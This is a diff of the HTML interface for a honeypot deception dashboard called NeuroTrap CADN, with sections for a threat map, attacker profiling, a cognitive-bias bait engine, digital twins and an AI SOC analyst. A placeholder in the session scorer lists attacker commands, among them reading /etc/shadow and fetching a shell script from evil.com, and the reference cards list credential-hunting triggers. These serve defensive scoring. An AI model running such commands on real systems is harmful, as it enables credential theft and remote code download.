-          <div class="feed-empty"><i class="fa-solid fa-circle-notch fa-spin"></i>Loading…</div>
+
+        <div style="position:relative" id="geo-map-wrap">
+          <div id="tmap-wrap" style="height:clamp(600px,calc(100vh - 230px),960px);width:100%"></div>
+
+          <!-- Consolidated stats overlay panel -->
+          <div class="tmap-panel" id="tmap-panel">
+            <div class="tmap-panel-hdr" style="margin-top:0">Filters · click to toggle</div>
+            <div id="tmap-legend-rows"></div>
+
+            <div class="tmap-panel-hdr">Status</div>
+            <span class="tmap-feed-badge" id="tmap-feed-badge"><i class="fa-solid fa-circle-nodes"></i> <span id="tmap-feed-badge-txt">Connecting…</span></span>
+            <div class="tmap-panel-stat-row"><span>Attacks / min</span><b id="tmap-kpi-aps">0</b></div>
+            <div class="tmap-panel-stat-row"><span>Total today</span><b id="tmap-kpi-total">0</b></div>
+
+            <div class="tmap-panel-hdr">Top 5 Attacking Countries</div>
+            <div id="tmap-top-attackers" class="tmap-country-list"></div>
+
+            <div class="tmap-panel-hdr">By Sensor</div>
+            <div id="tmap-sensor-breakdown"></div>
+
+            <div class="tmap-panel-hdr">By Attack Type</div>
+            <div id="tmap-type-breakdown"></div>
+
+            <div class="tmap-panel-hdr">Live Attack Log <span style="text-transform:none;letter-spacing:0;color:var(--text-muted)">· last 15</span></div>
+            <div id="tmap-log" class="tmap-log"></div>
+          </div>
+
+          <!-- Country click flyout -->
+          <div class="tmap-overlay tmap-country-flyout" id="tmap-country-flyout" style="display:none">
+            <button class="tmap-flyout-close" onclick="ThreatMap.closeCountryFlyout()"><i class="fa-solid fa-xmark"></i></button>
+            <div id="tmap-flyout-body"></div>
+          </div>
+
+          <!-- Arc / origin-dot hover tooltip -->
+          <div class="tmap-tooltip" id="tmap-tooltip" style="display:none"></div>
         </div>
       </div>
 
@@ -670,21 +679,21 @@
 
       <!-- KPIs -->
       <div class="inno-kpi-row" style="grid-template-columns:repeat(4,1fr)">
-        <div class="kpi-card" style="--kc:#22d3ee">
+        <div class="kpi-card" style="--kc:#ff5252">
           <div class="kpi-icon"><i class="fa-solid fa-users"></i></div>
           <div><div class="kpi-val" id="beh-kpi-profiles">—</div><div class="kpi-lbl">Profiles Analyzed</div></div>
         </div>
-        <div class="kpi-card" style="--kc:#f59e0b">
+        <div class="kpi-card" style="--kc:#ef5350">
           <div class="kpi-icon"><i class="fa-solid fa-layer-group"></i></div>
-          <div><div class="kpi-val" id="beh-kpi-sessions" style="color:#f59e0b">—</div><div class="kpi-lbl">Sessions Classified</div></div>
+          <div><div class="kpi-val" id="beh-kpi-sessions" style="color:#ef5350">—</div><div class="kpi-lbl">Sessions Classified</div></div>
         </div>
-        <div class="kpi-card" style="--kc:#a855f7">
+        <div class="kpi-card" style="--kc:#b71c1c">
           <div class="kpi-icon"><i class="fa-solid fa-terminal"></i></div>
-          <div><div class="kpi-val" id="beh-kpi-commands" style="color:#a855f7">—</div><div class="kpi-lbl">Commands Captured</div></div>
+          <div><div class="kpi-val" id="beh-kpi-commands" style="color:#b71c1c">—</div><div class="kpi-lbl">Commands Captured</div></div>
         </div>
-        <div class="kpi-card" style="--kc:#10b981">
+        <div class="kpi-card" style="--kc:#4caf50">
           <div class="kpi-icon"><i class="fa-solid fa-brain"></i></div>
-          <div><div class="kpi-val" id="beh-kpi-confidence" style="color:#10b981">—</div><div class="kpi-lbl">Avg ML Confidence</div></div>
+          <div><div class="kpi-val" id="beh-kpi-confidence" style="color:#4caf50">—</div><div class="kpi-lbl">Avg ML Confidence</div></div>
         </div>
       </div>
 
@@ -692,7 +701,7 @@
       <div style="display:grid;grid-template-columns:1fr 360px;gap:16px;margin-bottom:16px">
         <div class="card">
           <div class="card-head">
-            <i class="fa-solid fa-brain" style="color:#22d3ee"></i>
+            <i class="fa-solid fa-brain" style="color:#ff5252"></i>
             Intent Classification
             <span style="margin-left:auto;font-size:10px;color:var(--text-muted)">6 possible classes</span>
           </div>
@@ -702,7 +711,7 @@
         </div>
         <div class="card">
           <div class="card-head">
-            <i class="fa-solid fa-layer-group" style="color:#f59e0b"></i>
+            <i class="fa-solid fa-layer-group" style="color:#ef5350"></i>
             Attacker Tier
           </div>
           <div id="beh-tiers" style="padding:18px 20px 12px">
@@ -715,7 +724,7 @@
       <div style="display:grid;grid-template-columns:1fr 1fr;gap:16px;margin-bottom:16px">
         <div class="card">
           <div class="card-head">
-            <i class="fa-solid fa-bolt" style="color:#f43f5e"></i>
+            <i class="fa-solid fa-bolt" style="color:#e53935"></i>
             Attack Vector Breakdown
           </div>
           <div id="beh-attack-vectors" style="padding:18px 20px 12px">
@@ -724,7 +733,7 @@
         </div>
         <div class="card">
           <div class="card-head">
-            <i class="fa-solid fa-terminal" style="color:#10b981"></i>
+            <i class="fa-solid fa-terminal" style="color:#4caf50"></i>
             Top Captured Commands
             <span style="margin-left:auto;font-size:10px;color:var(--text-muted)">frequency ranked</span>
           </div>
@@ -737,7 +746,7 @@
       <!-- ML Confidence Distribution histogram -->
       <div class="card mb-4">
         <div class="card-head">
-          <i class="fa-solid fa-chart-column" style="color:#6366f1"></i>
+          <i class="fa-solid fa-chart-column" style="color:#e53935"></i>
           ML Classification Confidence Distribution
           <span style="margin-left:auto;font-size:10px;color:var(--text-muted)">sessions bucketed by confidence score</span>
         </div>
@@ -749,7 +758,7 @@
       <!-- Classified Profiles Table -->
       <div class="card">
         <div class="card-head">
-          <i class="fa-solid fa-table" style="color:#22d3ee"></i>
+          <i class="fa-solid fa-table" style="color:#ff5252"></i>
           Classified Attacker Profiles
           <span id="beh-table-count" style="margin-left:8px;font-size:11px;color:var(--text-muted);font-weight:400"></span>
           <button class="btn btn-sm btn-secondary" style="margin-left:auto" onclick="loadBehavior()">
@@ -781,11 +790,11 @@
     </section>
 
     <section class="section" id="sec-cbee">
-      <div class="inno-header" style="--ic:#f59e0b">
+      <div class="inno-header" style="--ic:#ef5350">
         <div class="inno-icon-wrap"><i class="fa-solid fa-brain"></i></div>
         <div style="flex:1;min-width:0">
           <div style="display:flex;align-items:center;gap:8px;margin-bottom:6px">
-            <span style="font-size:11px;font-weight:600;color:#f43f5e;display:flex;align-items:center;gap:3px"><i class="fa-solid fa-star"></i><i class="fa-solid fa-star"></i><i class="fa-solid fa-star"></i> Hard</span>
+            <span style="font-size:11px;font-weight:600;color:#e53935;display:flex;align-items:center;gap:3px"><i class="fa-solid fa-star"></i><i class="fa-solid fa-star"></i><i class="fa-solid fa-star"></i> Hard</span>
           </div>
           <div class="inno-title">Cognitive Bias Exploitation Engine</div>
           <div class="inno-sub">Weaponize attacker psychology — keep them trapped, deceived, and exposed longer. Based on Cialdini's Principles of Influence + MITRE ENGAGE adversary engagement taxonomy.</div>
@@ -793,32 +802,32 @@
       </div>
 
       <div class="inno-kpi-row">
-        <div class="kpi-card" style="--kc:#f59e0b"><div class="kpi-icon"><i class="fa-solid fa-users"></i></div><div><div class="kpi-val" id="cbee-kpi-profiles">—</div><div class="kpi-lbl">Active Profiles</div></div></div>
-        <div class="kpi-card" style="--kc:#f43f5e"><div class="kpi-icon"><i class="fa-solid fa-syringe"></i></div><div><div class="kpi-val" id="cbee-kpi-inj" style="color:#f43f5e">—</div><div class="kpi-lbl">Bait Injections</div></div></div>
-        <div class="kpi-card" style="--kc:#10b981"><div class="kpi-icon"><i class="fa-solid fa-hourglass-half"></i></div><div><div class="kpi-val" style="color:#10b981">3–6×</div><div class="kpi-lbl">Dwell Time</div></div></div>
-        <div class="kpi-card" style="--kc:#a855f7"><div class="kpi-icon"><i class="fa-solid fa-crosshairs"></i></div><div><div class="kpi-val" id="cbee-kpi-dom" style="color:#a855f7">—</div><div class="kpi-lbl">Top Bias</div></div></div>
+        <div class="kpi-card" style="--kc:#ef5350"><div class="kpi-icon"><i class="fa-solid fa-users"></i></div><div><div class="kpi-val" id="cbee-kpi-profiles">—</div><div class="kpi-lbl">Active Profiles</div></div></div>
+        <div class="kpi-card" style="--kc:#e53935"><div class="kpi-icon"><i class="fa-solid fa-syringe"></i></div><div><div class="kpi-val" id="cbee-kpi-inj" style="color:#e53935">—</div><div class="kpi-lbl">Bait Injections</div></div></div>
+        <div class="kpi-card" style="--kc:#4caf50"><div class="kpi-icon"><i class="fa-solid fa-hourglass-half"></i></div><div><div class="kpi-val" style="color:#4caf50">3–6×</div><div class="kpi-lbl">Dwell Time</div></div></div>
+        <div class="kpi-card" style="--kc:#b71c1c"><div class="kpi-icon"><i class="fa-solid fa-crosshairs"></i></div><div><div class="kpi-val" id="cbee-kpi-dom" style="color:#b71c1c">—</div><div class="kpi-lbl">Top Bias</div></div></div>
       </div>
 
       <div class="grid-2-1 mb-4">
         <div class="card">
           <div class="card-head">
-            <i class="fa-solid fa-chart-bar" style="color:#f59e0b"></i>Attacker Bias Profiles
+            <i class="fa-solid fa-chart-bar" style="color:#ef5350"></i>Attacker Bias Profiles
             <button class="btn btn-sm btn-secondary" style="margin-left:auto" onclick="loadCBEE()"><i class="fa-solid fa-rotate"></i></button>
           </div>
           <div class="card-body scroll-list" id="cbee-profiles" style="min-height:280px">
-            <div class="feed-empty"><i class="fa-solid fa-brain" style="font-size:24px;color:rgba(245,158,11,0.2)"></i>Loading…</div>
+            <div class="feed-empty"><i class="fa-solid fa-brain" style="font-size:24px;color:rgba(239,83,80,0.2)"></i>Loading…</div>
           </div>
         </div>
 
         <div style="display:flex;flex-direction:column;gap:16px">
           <div class="card">
-            <div class="card-head"><i class="fa-solid fa-syringe" style="color:#f43f5e"></i>Bait Injections</div>
+            <div class="card-head"><i class="fa-solid fa-syringe" style="color:#e53935"></i>Bait Injections</div>
             <div class="card-body scroll-short" id="cbee-injections">
-              <div class="feed-empty" style="min-height:80px"><i class="fa-solid fa-syringe" style="font-size:18px;color:rgba(244,63,94,0.2)"></i>None fired</div>
+              <div class="feed-empty" style="min-height:80px"><i class="fa-solid fa-syringe" style="font-size:18px;color:rgba(229,57,53,0.2)"></i>None fired</div>
             </div>
           </div>
           <div class="card">
-            <div class="card-head"><i class="fa-solid fa-flask-vial" style="color:#f59e0b"></i>Live Session Scorer</div>
+            <div class="card-head"><i class="fa-solid fa-flask-vial" style="color:#ef5350"></i>Live Session Scorer</div>
             <div class="card-body">
               <div class="field"><label>Commands (one per line)</label><textarea id="cbee-cmds" rows="4" placeholder="whoami&#10;cat /etc/shadow&#10;wget http://evil.com/shell.sh&#10;crontab -e"></textarea></div>
               <div class="field-row mb-4" style="margin-bottom:10px">
@@ -833,14 +842,14 @@
       </div>
 
       <div class="card">
-        <div class="card-head"><i class="fa-solid fa-book-open" style="color:#f59e0b"></i>5 Bias Dimensions — Cialdini's Principles + MITRE ENGAGE</div>
+        <div class="card-head"><i class="fa-solid fa-book-open" style="color:#ef5350"></i>5 Bias Dimensions — Cialdini's Principles + MITRE ENGAGE</div>
         <div class="card-body">
           <div class="bias-ref-grid">
-            <div class="bias-ref-card" style="--bc:rgba(245,158,11,0.3);--bh:rgba(245,158,11,0.55)"><div class="bias-ref-icon" style="background:rgba(245,158,11,0.12);color:#f59e0b"><i class="fa-solid fa-magnifying-glass"></i></div><div class="bias-ref-name" style="color:#f59e0b">Curiosity Gap</div><div class="bias-ref-desc">Incomplete secrets that compel completion. Truncated credentials and breadcrumb paths lead attackers deeper.</div><div class="bias-ref-signals"><b>Triggers:</b> find *.key · cat .env · ls /root</div></div>
-            <div class="bias-ref-card" style="--bc:rgba(168,85,247,0.3);--bh:rgba(168,85,247,0.55)"><div class="bias-ref-icon" style="background:rgba(168,85,247,0.12);color:#a855f7"><i class="fa-solid fa-check-double"></i></div><div class="bias-ref-name" style="color:#a855f7">Confirmation Bias</div><div class="bias-ref-desc">Fake evidence matching attacker beliefs. Plant data confirming their expected target environment.</div><div class="bias-ref-signals"><b>Triggers:</b> uname -a · cat /etc/os-release</div></div>
-            <div class="bias-ref-card" style="--bc:rgba(16,185,129,0.3);--bh:rgba(16,185,129,0.55)"><div class="bias-ref-icon" style="background:rgba(16,185,129,0.12);color:#10b981"><i class="fa-solid fa-coins"></i></div><div class="bias-ref-name" style="color:#10b981">Sunk Cost Trap</div><div class="bias-ref-desc">Reward early effort so attackers won't leave empty-handed — making them invest more time and reveal more.</div><div class="bias-ref-signals"><b>Triggers:</b> wget · git clone · pip install</div></div>
-            <div class="bias-ref-card" style="--bc:rgba(34,211,238,0.3);--bh:rgba(34,211,238,0.55)"><div class="bias-ref-icon" style="background:rgba(34,211,238,0.12);color:#22d3ee"><i class="fa-solid fa-user-tie"></i></div><div class="bias-ref-name" style="color:#22d3ee">Authority Signals</div><div class="bias-ref-desc">Fabricated C-level memos and emergency credentials that override attacker caution.</div><div class="bias-ref-signals"><b>Triggers:</b> sudo · cat /etc/shadow</div></div>
-            <div class="bias-ref-card" style="--bc:rgba(244,63,94,0.3);--bh:rgba(244,63,94,0.55)"><div class="bias-ref-icon" style="background:rgba(244,63,94,0.12);color:#f43f5e"><i class="fa-solid fa-hourglass-half"></i></div><div class="bias-ref-name" style="color:#f43f5e">Scarcity Framing</div><div class="bias-ref-desc">Urgency cues trigger rushed, careless, identity-revealing behavior from attackers.</div><div class="bias-ref-signals"><b>Triggers:</b> crontab · nohup · screen</div></div>
+            <div class="bias-ref-card" style="--bc:rgba(239,83,80,0.3);--bh:rgba(239,83,80,0.55)"><div class="bias-ref-icon" style="background:rgba(239,83,80,0.12);color:#ef5350"><i class="fa-solid fa-magnifying-glass"></i></div><div class="bias-ref-name" style="color:#ef5350">Curiosity Gap</div><div class="bias-ref-desc">Incomplete secrets that compel completion. Truncated credentials and breadcrumb paths lead attackers deeper.</div><div class="bias-ref-signals"><b>Triggers:</b> find *.key · cat .env · ls /root</div></div>
+            <div class="bias-ref-card" style="--bc:rgba(183,28,28,0.3);--bh:rgba(183,28,28,0.55)"><div class="bias-ref-icon" style="background:rgba(183,28,28,0.12);color:#b71c1c"><i class="fa-solid fa-check-double"></i></div><div class="bias-ref-name" style="color:#b71c1c">Confirmation Bias</div><div class="bias-ref-desc">Fake evidence matching attacker beliefs. Plant data confirming their expected target environment.</div><div class="bias-ref-signals"><b>Triggers:</b> uname -a · cat /etc/os-release</div></div>
+            <div class="bias-ref-card" style="--bc:rgba(76,175,80,0.3);--bh:rgba(76,175,80,0.55)"><div class="bias-ref-icon" style="background:rgba(76,175,80,0.12);color:#4caf50"><i class="fa-solid fa-coins"></i></div><div class="bias-ref-name" style="color:#4caf50">Sunk Cost Trap</div><div class="bias-ref-desc">Reward early effort so attackers won't leave empty-handed — making them invest more time and reveal more.</div><div class="bias-ref-signals"><b>Triggers:</b> wget · git clone · pip install</div></div>
+            <div class="bias-ref-card" style="--bc:rgba(255,82,82,0.3);--bh:rgba(255,82,82,0.55)"><div class="bias-ref-icon" style="background:rgba(255,82,82,0.12);color:#ff5252"><i class="fa-solid fa-user-tie"></i></div><div class="bias-ref-name" style="color:#ff5252">Authority Signals</div><div class="bias-ref-desc">Fabricated C-level memos and emergency credentials that override attacker caution.</div><div class="bias-ref-signals"><b>Triggers:</b> sudo · cat /etc/shadow</div></div>
+            <div class="bias-ref-card" style="--bc:rgba(229,57,53,0.3);--bh:rgba(229,57,53,0.55)"><div class="bias-ref-icon" style="background:rgba(229,57,53,0.12);color:#e53935"><i class="fa-solid fa-hourglass-half"></i></div><div class="bias-ref-name" style="color:#e53935">Scarcity Framing</div><div class="bias-ref-desc">Urgency cues trigger rushed, careless, identity-revealing behavior from attackers.</div><div class="bias-ref-signals"><b>Triggers:</b> crontab · nohup · screen</div></div>
           </div>
         </div>
       </div>
@@ -849,11 +858,11 @@
 
     <!-- ════════════ INNOVATION 05 · ATTACKER DIGITAL TWIN ════════════ -->
     <section class="section" id="sec-twin">
-      <div class="inno-header" style="--ic:#38bdf8">
+      <div class="inno-header" style="--ic:#ef5350">
         <div class="inno-icon-wrap"><i class="fa-solid fa-clone"></i></div>
         <div style="flex:1;min-width:0">
           <div style="display:flex;align-items:center;gap:8px;margin-bottom:6px">
-            <span style="font-size:11px;font-weight:600;color:#f59e0b;display:flex;align-items:center;gap:3px"><i class="fa-solid fa-star"></i><i class="fa-solid fa-star"></i><i class="fa-solid fa-star"></i> High</span>
+            <span style="font-size:11px;font-weight:600;color:#ef5350;display:flex;align-items:center;gap:3px"><i class="fa-solid fa-star"></i><i class="fa-solid fa-star"></i><i class="fa-solid fa-star"></i> High</span>
           </div>
           <div class="inno-title">Attacker Digital Twin</div>
           <div class="inno-sub">A living virtual replica of each adversary — fuses TTPs, tooling, timing &amp; psychology, tracks their kill-chain position, then predicts the next move and runs them forward in simulation so deception can pre-stage traps.</div>
@@ -862,16 +871,19 @@
       </div>
 
       <div class="inno-kpi-row">
-        <div class="kpi-card" style="--kc:#38bdf8"><div class="kpi-icon"><i class="fa-solid fa-clone"></i></div><div><div class="kpi-val" id="twin-kpi-count">—</div><div class="kpi-lbl">Active Twins</div></div></div>
-        <div class="kpi-card" style="--kc:#f43f5e"><div class="kpi-icon"><i class="fa-solid fa-gauge-high"></i></div><div><div class="kpi-val" id="twin-kpi-threat" style="color:#f43f5e">—</div><div class="kpi-lbl">Top Threat Score</div></div></div>
-        <div class="kpi-card" style="--kc:#10b981"><div class="kpi-icon"><i class="fa-solid fa-bullseye"></i></div><div><div class="kpi-val" id="twin-kpi-conf" style="color:#10b981">—</div><div class="kpi-lbl">Avg Model Confidence</div></div></div>
-        <div class="kpi-card" style="--kc:#a855f7"><div class="kpi-icon"><i class="fa-solid fa-skull"></i></div><div><div class="kpi-val" id="twin-kpi-impact" style="color:#a855f7">—</div><div class="kpi-lbl">At Final Kill-Chain Stage</div></div></div>
+        <div class="kpi-card" style="--kc:#ef5350"><div class="kpi-icon"><i class="fa-solid fa-clone"></i></div><div><div class="kpi-val" id="twin-kpi-count">—</div><div class="kpi-lbl">Active Twins</div></div></div>
+        <div class="kpi-card" style="--kc:#e53935"><div class="kpi-icon"><i class="fa-solid fa-gauge-high"></i></div><div><div class="kpi-val" id="twin-kpi-threat" style="color:#e53935">—</div><div class="kpi-lbl">Top Threat Score</div></div></div>
+        <div class="kpi-card" style="--kc:#4caf50"><div class="kpi-icon"><i class="fa-solid fa-bullseye"></i></div><div><div class="kpi-val" id="twin-kpi-conf" style="color:#4caf50">—</div><div class="kpi-lbl">Avg Model Confidence</div></div></div>
+        <div class="kpi-card" style="--kc:#b71c1c"><div class="kpi-icon"><i class="fa-solid fa-skull"></i></div><div><div class="kpi-val" id="twin-kpi-impact" style="color:#b71c1c">—</div><div class="kpi-lbl">At Final Kill-Chain Stage</div></div></div>
       </div>
 
       <div style="display:grid;grid-template-columns:300px 1fr;gap:16px;align-items:start">
         <!-- Twin roster -->
         <div class="card" style="align-self:start">
-          <div class="card-head"><i class="fa-solid fa-list-ul" style="color:#38bdf8"></i>Twin Roster</div>
+          <div class="card-head"><i class="fa-solid fa-list-ul" style="color:#ef5350"></i>Twin Roster</div>
+          <div style="padding:8px 8px 0">
+            <input type="text" id="twin-roster-search" class="filter-input" placeholder="Search by IP…" oninput="renderTwinList()" style="width:100%">
+          </div>
           <div class="card-body scroll-list" id="twin-list" style="min-height:420px;padding:8px">
             <div style="color:var(--t4);text-align:center;padding:32px;font-size:12px">Loading twins…</div>
           </div>
@@ -880,31 +892,31 @@
         <!-- Selected twin -->
         <div style="display:flex;flex-direction:column;gap:16px;min-width:0">
           <div class="card">
-            <div class="card-head"><i class="fa-solid fa-fingerprint" style="color:#38bdf8"></i>Digital Twin <span id="twin-sel-ip" style="margin-left:8px;color:var(--t3);font-weight:400;font-family:var(--mono);font-size:12px"></span><span id="twin-sel-conf" style="margin-left:auto;font-size:11px;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0"></span></div>
+            <div class="card-head"><i class="fa-solid fa-fingerprint" style="color:#ef5350"></i>Digital Twin <span id="twin-sel-ip" style="margin-left:8px;color:var(--t3);font-weight:400;font-family:var(--mono);font-size:12px"></span><span id="twin-sel-conf" style="margin-left:auto;font-size:11px;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0"></span></div>
             <div class="card-body" id="twin-detail">
               <div style="color:var(--t4);text-align:center;padding:48px;font-size:12px">Select a twin from the roster</div>
             </div>
           </div>
 
           <div class="card">
-            <div class="card-head"><i class="fa-solid fa-diagram-project" style="color:#38bdf8"></i>Kill-Chain Progression</div>
+            <div class="card-head"><i class="fa-solid fa-diagram-project" style="color:#ef5350"></i>Kill-Chain Progression</div>
             <div class="card-body" id="twin-killchain"><div style="color:var(--t4);text-align:center;padding:24px;font-size:12px">—</div></div>
           </div>
 
           <div style="display:grid;grid-template-columns:1fr 1fr;gap:16px">
             <div class="card">
-              <div class="card-head"><i class="fa-solid fa-wand-sparkles" style="color:#f59e0b"></i>Predicted Next Move</div>
+              <div class="card-head"><i class="fa-solid fa-wand-sparkles" style="color:#ef5350"></i>Predicted Next Move</div>
               <div class="card-body" id="twin-predictions"><div style="color:var(--t4);text-align:center;padding:24px;font-size:12px">—</div></div>
             </div>
             <div class="card">
-              <div class="card-head"><i class="fa-solid fa-chess" style="color:#a855f7"></i>Recommended Deception</div>
+              <div class="card-head"><i class="fa-solid fa-chess" style="color:#b71c1c"></i>Recommended Deception</div>
               <div class="card-body" id="twin-reco"><div style="color:var(--t4);text-align:center;padding:24px;font-size:12px">—</div></div>
             </div>
           </div>
 
           <div class="card">
             <div class="card-head">
-              <i class="fa-solid fa-forward" style="color:#38bdf8"></i>Forward Simulation — "Twin Running Ahead"
+              <i class="fa-solid fa-forward" style="color:#ef5350"></i>Forward Simulation — "Twin Running Ahead"
               <div style="margin-left:auto;display:flex;align-items:center;gap:8px">
                 <label style="font-size:11px;color:var(--t3)">Steps</label>
                 <input id="twin-sim-steps" type="number" value="6" min="1" max="12" style="width:60px;padding:4px 8px">
@@ -919,11 +931,11 @@
 
     <!-- ════════════ INNOVATION 06 · AI SOC ANALYST ════════════ -->
     <section class="section" id="sec-soc">
-      <div class="inno-header" style="--ic:#a855f7">
+      <div class="inno-header" style="--ic:#b71c1c">
         <div class="inno-icon-wrap"><i class="fa-solid fa-user-shield"></i></div>
         <div style="flex:1;min-width:0">
           <div style="display:flex;align-items:center;gap:8px;margin-bottom:6px">
-            <span id="soc-llm-badge" style="font-size:11px;font-weight:600;color:#f59e0b;display:flex;align-items:center;gap:4px"><i class="fa-solid fa-circle" style="font-size:7px"></i> Heuristic mode</span>
+            <span id="soc-llm-badge" style="font-size:11px;font-weight:600;color:#ef5350;display:flex;align-items:center;gap:4px"><i class="fa-solid fa-circle" style="font-size:7px"></i> Heuristic mode</span>
           </div>
           <div class="inno-title">AI SOC Analyst</div>
           <div class="inno-sub">An LLM-assisted analyst on top of the detection &amp; behavior data — auto-triages every threat actor with a verdict and recommended action, writes per-attacker incident reports (MITRE TTPs + assessment), and answers free-form questions about the live SOC picture.</div>
@@ -932,16 +944,16 @@
       </div>
 
       <div class="inno-kpi-row">
-        <div class="kpi-card" style="--kc:#a855f7"><div class="kpi-icon"><i class="fa-solid fa-list-check"></i></div><div><div class="kpi-val" id="soc-kpi-actors">—</div><div class="kpi-lbl">Actors Tracked</div></div></div>
-        <div class="kpi-card" style="--kc:#f43f5e"><div class="kpi-icon"><i class="fa-solid fa-triangle-exclamation"></i></div><div><div class="kpi-val" id="soc-kpi-action" style="color:#f43f5e">—</div><div class="kpi-lbl">Need Action</div></div></div>
-        <div class="kpi-card" style="--kc:#f59e0b"><div class="kpi-icon"><i class="fa-solid fa-bolt"></i></div><div><div class="kpi-val" id="soc-kpi-events" style="color:#f59e0b">—</div><div class="kpi-lbl">Events / 24h</div></div></div>
-        <div class="kpi-card" style="--kc:#10b981"><div class="kpi-icon"><i class="fa-solid fa-file-shield"></i></div><div><div class="kpi-val" id="soc-kpi-reports" style="color:#10b981">—</div><div class="kpi-lbl">Reports Filed</div></div></div>
+        <div class="kpi-card" style="--kc:#b71c1c"><div class="kpi-icon"><i class="fa-solid fa-list-check"></i></div><div><div class="kpi-val" id="soc-kpi-actors">—</div><div class="kpi-lbl">Actors Tracked</div></div></div>
+        <div class="kpi-card" style="--kc:#e53935"><div class="kpi-icon"><i class="fa-solid fa-triangle-exclamation"></i></div><div><div class="kpi-val" id="soc-kpi-action" style="color:#e53935">—</div><div class="kpi-lbl">Need Action</div></div></div>
+        <div class="kpi-card" style="--kc:#ef5350"><div class="kpi-icon"><i class="fa-solid fa-bolt"></i></div><div><div class="kpi-val" id="soc-kpi-events" style="color:#ef5350">—</div><div class="kpi-lbl">Events / 24h</div></div></div>
+        <div class="kpi-card" style="--kc:#4caf50"><div class="kpi-icon"><i class="fa-solid fa-file-shield"></i></div><div><div class="kpi-val" id="soc-kpi-reports" style="color:#4caf50">—</div><div class="kpi-lbl">Reports Filed</div></div></div>
       </div>
 
       <div style="display:grid;grid-template-columns:360px 1fr;gap:16px;align-items:start">
         <!-- Triage queue -->
         <div class="card" style="align-self:start">
-          <div class="card-head"><i class="fa-solid fa-list-check" style="color:#a855f7"></i>Triage Queue</div>
+          <div class="card-head"><i class="fa-solid fa-list-check" style="color:#b71c1c"></i>Triage Queue</div>
           <div class="card-body scroll-list" id="soc-queue" style="min-height:300px;padding:8px">
             <div style="color:var(--t4);text-align:center;padding:32px;font-size:12px">Loading queue…</div>
           </div>
@@ -951,7 +963,7 @@
         <div style="display:flex;flex-direction:column;gap:16px;min-width:0">
           <div class="card">
             <div class="card-head">
-              <i class="fa-solid fa-file-shield" style="color:#a855f7"></i>Incident Report
+              <i class="fa-solid fa-file-shield" style="color:#b71c1c"></i>Incident Report
               <span id="soc-report-ip" style="margin-left:8px;color:var(--t3);font-weight:400;font-family:var(--mono);font-size:12px"></span>
               <span id="soc-report-src" style="margin-left:auto;font-size:10px;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0"></span>
             </div>
@@ -961,12 +973,18 @@
           </div>
 
           <div class="card">
-            <div class="card-head"><i class="fa-solid fa-comments" style="color:#a855f7"></i>Ask the Analyst</div>
+            <div class="card-head"><i class="fa-solid fa-comments" style="color:#b71c1c"></i>Ask the Analyst</div>
             <div class="card-body">
               <div id="soc-chat-log" style="display:flex;flex-direction:column;gap:8px;max-height:240px;overflow:auto;margin-bottom:10px"></div>
               <div style="display:flex;gap:8px">
-                <input id="soc-chat-input" type="text" placeholder="e.g. what is the top threat? what should I block?" style="flex:1;padding:8px 12px" onkeydown="if(event.key==='Enter')socAsk()">
+                <input id="soc-chat-input" type="text" placeholder="e.g. who is the top threat? where should I focus deception effort?" style="flex:1;padding:8px 12px" onkeydown="if(event.key==='Enter')socAsk()">
                 <button class="btn btn-sm btn-primary admin-only" onclick="socAsk()"><i class="fa-solid fa-paper-plane"></i> Ask</button>
+              </div>
+              <div style="display:flex;gap:6px;flex-wrap:wrap;margin-top:10px">
+                <button class="btn btn-sm btn-secondary admin-only" onclick="socQuickAction('who_to_bait')">Which attackers should I deploy bait to?</button>
+                <button class="btn btn-sm btn-secondary admin-only" onclick="socQuickAction('deepest_session')">Who has the deepest session?</button>
+                <button class="btn btn-sm btn-secondary admin-only" onclick="socQuickAction('most_sophisticated')">Which attacker is most sophisticated?</button>
+                <button class="btn btn-sm btn-secondary admin-only" onclick="socQuickAction('deception_tactics')">Recommend deception tactics for top threats</button>
               </div>
             </div>
           </div>
@@ -982,7 +1000,7 @@
 <div class="modal-overlay hidden" id="hp-modal" onclick="if(event.target===this)closeHpModal()">
   <div class="modal-box" style="max-width:740px;max-height:88vh;overflow-y:auto">
     <div class="modal-head">
-      <i class="fa-solid fa-terminal" style="color:#f59e0b;font-size:18px"></i>
+      <i class="fa-solid fa-terminal" style="color:#ef5350;font-size:18px"></i>
       <div>
         <div class="modal-title" id="hp-modal-ip">—</div>
         <div class="modal-sub">Honeypot Attack Detail</div>
@@ -1023,7 +1041,7 @@
       </div>
     </div>
     <div class="modal-foot">
-      <button class="btn btn-danger admin-only" onclick="blockIP()"><i class="fa-solid fa-ban"></i> Block IP</button>
+      <button class="btn btn-primary admin-only" onclick="escalateIP()"><i class="fa-solid fa-eye"></i> Escalate Monitoring</button>
       <button class="btn btn-secondary" onclick="closeModal()"><i class="fa-solid fa-xmark"></i> Close</button>
     </div>
   </div>
@@ -1035,33 +1053,33 @@
   display:flex;align-items:center;justify-content:center;z-index:9999;
 ">
   <div style="
-    background:var(--surface,#12141a);border:1px solid var(--border2,rgba(255,255,255,0.1));
+    background:var(--surface,#0a0a0a);border:1px solid var(--border2,rgba(255,82,82,0.1));
     border-radius:16px;width:380px;max-width:94vw;padding:36px 32px;
-    box-shadow:0 32px 100px rgba(0,0,0,0.8),inset 0 1px 0 rgba(255,255,255,0.05);
+    box-shadow:0 32px 100px rgba(0,0,0,0.8),inset 0 1px 0 rgba(255,82,82,0.05);
     animation:modalIn 0.3s cubic-bezier(0.34,1.56,0.64,1);
   ">
     <div style="text-align:center;margin-bottom:28px">
-      <div style="width:52px;height:52px;background:linear-gradient(135deg,#6366f1,#22d3ee);border-radius:14px;display:flex;align-items:center;justify-content:center;font-size:22px;font-weight:900;color:#fff;margin:0 auto 14px">N</div>
-      <div style="font-size:18px;font-weight:700;color:var(--t1,#f1f5f9)">NeuroTrap CADN</div>
-      <div style="font-size:11px;color:var(--t3,#64748b);margin-top:4px">Security Operations Center</div>
+      <div style="width:52px;height:52px;background:linear-gradient(135deg,#e53935,#ff5252);border-radius:14px;display:flex;align-items:center;justify-content:center;font-size:22px;font-weight:900;color:#ffffff;margin:0 auto 14px">N</div>
+      <div style="font-size:18px;font-weight:700;color:var(--t1,#ffffff)">NeuroTrap CADN</div>
+      <div style="font-size:11px;color:var(--t3,#8a8a8a);margin-top:4px">Security Operations Center</div>
     </div>
 
     <div id="login-step-password">
       <div style="margin-bottom:14px">
